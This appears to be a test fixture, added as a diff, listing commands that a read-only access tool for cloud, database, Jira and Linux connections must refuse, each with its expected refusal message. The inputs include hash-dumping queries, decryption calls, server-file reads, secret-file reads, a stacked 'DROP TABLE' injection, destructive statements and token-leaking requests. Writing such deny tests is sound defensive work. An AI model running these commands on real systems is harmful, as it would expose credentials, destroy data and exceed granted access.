@@ -1,0 +1,206 @@
+{
+ "azure": {
+  "Read another subscription by its id": [
+   ["group list --subscription 22222222-2222-2222-2222-222222222222", "its own subscription and no other"],
+   ["resource show --ids /subscriptions/22222222-2222-2222-2222-222222222222/x", "is not this connection's subscription"]
+  ],
+  "Send the session to an address that is not Microsoft's": [
+   ["rest --method GET --url https://example.invalid/x", "would send the owner's token"]
+  ]
+ },
+ "azuresql": {
+  "Change data or an object: no statement but a read, and nothing is ever saved": [
+   ["DELETE FROM dbo.t WHERE id = 5", "only a SELECT"],
+   ["SELECT 1 AS n; DROP TABLE dbo.t", "DROP is not of a read"],
+   ["SELECT 1 AS n INTO dbo.t", "INTO is not of a read"]
+  ],
+  "Show the hash of a password, or what a key protects": [
+   ["SELECT password_hash FROM sys.sql_logins", "hash of the passwords"],
+   ["SELECT DECRYPTBYKEY(c) AS v FROM dbo.t", "opens what a key or a password protects"]
+  ],
+  "Open a file or another server": [
+   ["SELECT * FROM sys.fn_get_audit_file('x', DEFAULT, DEFAULT)", "another server, or a file"],
+   ["SELECT id FROM lnk.db.dbo.orders", "linked server"]
+  ],
+  "Hold a lock that stops others": [
+   ["SELECT c FROM dbo.t WITH (TABLOCKX)", "holds a lock"]
+  ]
+ },
+ "db2": {
+  "Change data or an object: no statement but a read, and nothing is ever saved": [
+   ["DELETE FROM s.t WHERE id = 1", "only a SELECT"],
+   ["DROP TABLE s.t", "only a SELECT"],
+   ["SELECT id FROM FINAL TABLE (INSERT INTO s.t (c) VALUES (1))", "INSERT is not of a read"]
+  ],
+  "Show the password of another server, or what a password protects": [
+   ["SELECT * FROM syscat.useroptions", "password of another server"],
+   ["SELECT DECRYPT_CHAR(c, 'x') FROM s.t", "opens what a password protects"]
+  ],
+  "Open a file, a web address, a queue or another server": [
+   ["SELECT UTL_FILE.FOPEN('D', 'f', 'w') FROM sysibm.sysdummy1", "may write a file"],
+   ["SELECT SYSTOOLS.HTTPGETCLOB('http://example.com', '') FROM sysibm.sysdummy1", "web address"],
+   ["SELECT * FROM TABLE(DB2MQ.MQRECEIVEALL()) AS q", "message of a queue"],
+   ["SELECT * FROM other.s.t", "a table of another server"]
+  ],
+  "Hold a lock that stops others": [
+   ["SELECT c FROM s.t WITH RR", "keep locks"]
+  ]
+ },
+ "devops": {
+  "Read another organization": [
+   ["repos pr list --organization https://dev.azure.com/other --project P", "its own organization and no other"],
+   ["rest --method GET --url https://dev.azure.com/other/_apis/projects", "this connection's organization"]
+  ],
+  "Use a personal token saved on this machine": [
+   "tests.systems.devops.test_run.ACommand.test_nothing_the_owner_saved_is_looked_at"
+  ],
+  "Bring a file whose name says that it holds a secret": [
+   ["rest --method GET --url https://dev.azure.com/contoso/P/_apis/git/repositories/app/items?path=/.env", "holds a secret"]
+  ]
+ },
+ "ibmi": {
+  "Change data or an object: no statement but a read, and nothing is ever saved": [
+   ["DELETE FROM lib.t WHERE id = 1", "only a SELECT"],
+   ["DROP TABLE lib.t", "only a SELECT"],
+   ["SELECT id FROM FINAL TABLE (INSERT INTO lib.t (c) VALUES (1))", "INSERT is not of a read"]
+  ],
+  "Run a command or a program by QCMDEXC": [
+   ["SELECT QSYS2.QCMDEXC('CRTLIB X') FROM sysibm.sysdummy1", "runs a command of the system"],
+   ["CALL qsys2.qcmdexc('CRTLIB X')", "only a SELECT"]
+  ],
+  "Open a file of the server's folders, a web address or another server, send a mail, or take a message out of a queue": [
+   ["SELECT * FROM TABLE(QSYS2.IFS_READ('/home/x')) AS f", "file of the server's folders"],
+   ["SELECT QSYS2.HTTP_GET('http://example.com', '') FROM sysibm.sysdummy1", "goes to a web address"],
+   ["SELECT * FROM other.lib.t", "a table of another system"],
+   ["SELECT SYSTOOLS.SEND_EMAIL('a@example.com', 'x', 'y') FROM sysibm.sysdummy1", "sends a mail"],
+   ["SELECT * FROM TABLE(QSYS2.RECEIVE_DATA_QUEUE('Q', 'LIB')) AS d", "takes the message out of its queue"]
+  ],
+  "Show a password, or what one protects": [
+   ["SELECT * FROM qsys2.environment_variable_info", "may have a password"],
+   ["SELECT DECRYPT_CHAR(c, 'x') FROM lib.t", "opens what a password protects"]
+  ],
+  "Hold a lock that stops others": [
+   ["SELECT c FROM lib.t WITH RS", "keep locks"]
+  ]
+ },
+ "jira": {
+  "Create, change, comment, move or delete anything": [
+   ["/rest/api/2/issue/ABC-1?_method=DELETE", "not the name of a parameter"],
+   ["/rest/api/2/issue/ABC-1?updateHistory=true", "writes the ticket down"],
+   ["/secure/DeleteIssue!default.jspa?id=1", "only these interfaces"]
+  ],
+  "Bring an attachment, or any other file": [
+   ["/secure/attachment/1/a.txt", "only these interfaces"]
+  ],
+  "Sign in as anyone else, or follow a redirect": [
+   ["/rest/api/2/myself?os_username=a&os_password=b", "signs in as another"],
+   "tests.systems.jira.test_run.Reads.test_it_follows_no_redirect"
+  ]
+ },
+ "linux": {
+  "Write, move or delete a file": [
+   ["cat a > b", "writes a file"],
+   ["mv a b", "writes, moves or deletes a file"],
+   ["rm a", "writes, moves or deletes a file"]
+  ],
+  "Run a script, or anything as another user": [
+   ["./x.sh", "nobody has reviewed"],
+   ["bash x.sh", "nobody has reviewed"],
+   ["sudo ls", "nothing runs as another user"]
+  ],
+  "Start, stop or restart a service": [
+   ["systemctl start x", "changes the machine"],
+   ["systemctl stop x", "changes the machine"],
+   ["systemctl restart x", "changes the machine"]
+  ],
+  "Start, clear or pause a DAG, or read its variables or its connections": [
+   ["airflow dags trigger load_sales", "changes Airflow"],
+   ["airflow tasks clear load_sales", "changes Airflow"],
+   ["airflow dags pause load_sales", "changes Airflow"],
+   ["airflow variables get x", "shows passwords"],
+   ["airflow connections get x", "shows passwords"]
+  ],
+  "Read a file whose name says that it holds a secret": [
+   ["cat /srv/app/app.env", "may hold a secret"]
+  ]
+ },
+ "mongodb": {
+  "Change a document, a collection, an index, a user or the server: no command nor stage but those that read. MongoDB has no session that holds to it besides, so a login that only reads is the second lock": [
+   ["{\"delete\": \"orders\", \"deletes\": []}", "changes data"],
+   ["{\"drop\": \"orders\"}", "changes data"],
+   ["{\"createIndexes\": \"orders\", \"indexes\": []}", "changes data"],
+   ["{\"createUser\": \"x\", \"pwd\": \"x\", \"roles\": []}", "changes the server"],
+   ["{\"shutdown\": 1}", "changes the server"],
+   ["{\"aggregate\": \"orders\", \"pipeline\": [{\"$out\": \"copy\"}]}", "changes data"]
+  ],
+  "Read the collections where MongoDB keeps the hash of the passwords, the log of what was written, which has them too, and the keys that its servers sign with": [
+   ["{\"find\": \"system.users\", \"$db\": \"admin\"}", "hash of the passwords"],
+   ["{\"find\": \"oplog.rs\", \"$db\": \"local\"}", "hash of the passwords"],
+   ["{\"find\": \"system.keys\", \"$db\": \"admin\"}", "keys of the server"]
+  ],
+  "Stop what others run, or those who write": [
+   ["{\"killOp\": 1, \"op\": 5}", "stops what others run"],
+   ["{\"validate\": \"orders\"}", "stops those who write"]
+  ]
+ },
+ "oracle": {
+  "Change data or an object: no statement but a read, in a transaction that only reads, and nothing is ever saved": [
+   ["DELETE FROM s.t WHERE id = 1", "only a SELECT"],
+   ["DROP TABLE s.t", "only a SELECT"]
+  ],
+  "Show the hash of a password, or the password of a link": [
+   ["SELECT name, password FROM sys.user$", "hash of the passwords"],
+   ["SELECT name, passwordx FROM sys.link$", "password of another database"]
+  ],
+  "Open a file or a web address, send a mail, or run a job": [
+   ["SELECT UTL_FILE.FOPEN('D', 'f', 'w') FROM DUAL", "may write a file"],
+   ["SELECT HTTPURITYPE('http://example.com').GETCLOB() FROM DUAL", "opens a web address"],
+   ["SELECT UTL_MAIL.SEND('a@example.com') FROM DUAL", "send something"],
+   ["SELECT DBMS_SCHEDULER.RUN_JOB('J') FROM DUAL", "run what it is given"]
+  ],
+  "Hold a lock that stops others": [
+   ["SELECT c FROM s.t FOR UPDATE", "UPDATE is not of a read"],
+   ["LOCK TABLE s.t IN EXCLUSIVE MODE", "only a SELECT"]
+  ]
+ },
+ "postgresql": {
+  "Change data or an object: no statement but a read, in a transaction that only reads and is always undone": [
+   ["DELETE FROM s.t WHERE id = 1", "only a SELECT"],
+   ["DROP TABLE s.t", "only a SELECT"],
+   ["WITH c AS (DELETE FROM s.t RETURNING *) SELECT * FROM c", "DELETE is not of a read"]
+  ],
+  "Show the hash of a password, the password of another server, or what a password protects": [
+   ["SELECT rolpassword FROM pg_authid", "hash of the passwords"],
+   ["SELECT * FROM pg_user_mappings", "password of another server"],
+   ["SELECT pgp_sym_decrypt(c, 'x') FROM s.t", "opens what a password protects"]
+  ],
+  "Open a file of the server, or another server by dblink": [
+   ["SELECT pg_read_file('x')", "file of the server"],
+   ["SELECT dblink_exec('dbname=other', 'DELETE FROM s.t')", "reaches another server"]
+  ],
+  "End or stop what others run, or hold a lock that does": [
+   ["SELECT pg_terminate_backend(1)", "what others run"],
+   ["SELECT pg_cancel_backend(1)", "what others run"],
+   ["SELECT * FROM s.t FOR SHARE", "keeps a lock"]
+  ]
+ },
+ "sqlserver": {
+  "Change data or an object: no statement but a read, and nothing is ever saved": [
+   ["DELETE FROM dbo.t WHERE id = 5", "only a SELECT"],
+   ["SELECT 1 AS n; DROP TABLE dbo.t", "DROP is not of a read"],
+   ["SELECT 1 AS n INTO dbo.t", "INTO is not of a read"]
+  ],
+  "Show the hash of a password, what a key protects, or the commands of the jobs, which often have a password": [
+   ["SELECT password_hash FROM sys.sql_logins", "hash of the passwords"],
+   ["SELECT DECRYPTBYKEY(c) AS v FROM dbo.t", "opens what a key or a password protects"],
+   ["SELECT command FROM msdb.dbo.sysjobsteps", "the commands of the jobs"]
+  ],
+  "Open a file of the server, or a server that is not on its list": [
+   ["SELECT * FROM sys.fn_get_audit_file('x', DEFAULT, DEFAULT)", "another server, or a file"],
+   ["SELECT id FROM lnk.db.dbo.orders", "linked server"]
+  ],
+  "Hold a lock that stops others": [
+   ["SELECT c FROM dbo.t WITH (TABLOCKX)", "holds a lock"]
+  ]
+ }
+}
